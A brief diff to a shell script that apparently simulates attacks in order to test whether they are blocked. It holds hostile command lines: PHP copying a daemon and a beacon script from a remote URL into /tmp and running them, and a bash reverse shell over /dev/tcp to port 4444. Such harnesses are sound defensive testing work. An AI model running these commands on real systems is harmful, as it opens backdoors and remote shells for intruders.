@@ -145,7 +145,8 @@ backdoor() { in_php "copy('$url/nfs', '/tmp/CPconfigdaemon'); chmod('/tmp/CPconf
 beacon() { in_php "copy('$url/beacon.sh', '/tmp/beacon.sh');"; in_shell "sh /tmp/beacon.sh $marks/beacon"; }
 reverse_shell() {
     listen_and_send "touch $marks/reverse; exit"
-    in_shell "bash -c 'bash -i >&/dev/tcp/127.0.0.1/4444 0>&1'"
+    # The request ends after the shell. If it was refused, nobody will connect any more.
+    in_shell "bash -c 'bash -i >&/dev/tcp/127.0.0.1/4444 0>&1'" && kill $listener
     wait $listener
 }
 web_shell() {
